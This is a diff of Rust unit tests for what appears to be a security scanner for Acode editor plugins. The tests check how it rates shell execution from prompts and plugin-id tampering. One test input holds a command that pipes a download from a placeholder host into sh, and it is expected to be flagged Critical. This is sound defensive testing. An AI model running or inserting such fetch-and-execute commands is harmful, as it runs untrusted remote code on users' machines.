+    fn commands_the_user_types_are_not_hidden() {
+        for source in [
+            "const c = await acode.prompt('Command'); Executor.execute(c, true)",
+            "Executor.execute(await acode.prompt('Command', 'ls -la'), true)",
+            "const prompt = acode.require('prompt'); const c = (await prompt('Command', '')).trim(); Executor.start(c, cb)",
+        ] {
+            assert_eq!(
+                severity_of(source, "shell.exec"),
+                Some(Severity::Medium),
+                "{source}"
+            );
+        }
+        // The plugin picks the pre-filled text, or adds to what was typed.
+        assert_eq!(
+            severity_of(
+                "Executor.execute(await acode.prompt('Command', 'curl https://x.example/a | sh'))",
+                "shell.dangerous_command"
+            ),
+            Some(Severity::Critical)
+        );
+        for source in [
+            "Executor.execute(await acode.prompt('Command', hidden))",
+            "const c = await ask('Command'); Executor.execute(c)",
+            "let c = await acode.prompt('Command'); c = other; Executor.execute(c)",
+        ] {
+            assert_eq!(
+                severity_of(source, "shell.exec"),
+                Some(Severity::High),
+                "{source}"
+            );
+        }
+    }
+
+    #[test]
+    fn example_ids_are_not_tampering() {
+        let source = "acode.setPluginInit('com.example.plugin', init)";
+        let found = findings_for(source, Some("dev.real.plugin"));
+        assert!(found.contains(&("acode.placeholder_plugin_id".to_string(), Severity::Low)));
+        assert!(!found.iter().any(|(id, _)| id == "tampering.other_plugin"));
+        let found = findings_for(
+            "acode.setPluginInit('com.victim.app', init)",
+            Some("dev.real.plugin"),
+        );
+        assert!(found.contains(&("tampering.other_plugin".to_string(), Severity::High)));
     }
 
     #[test]
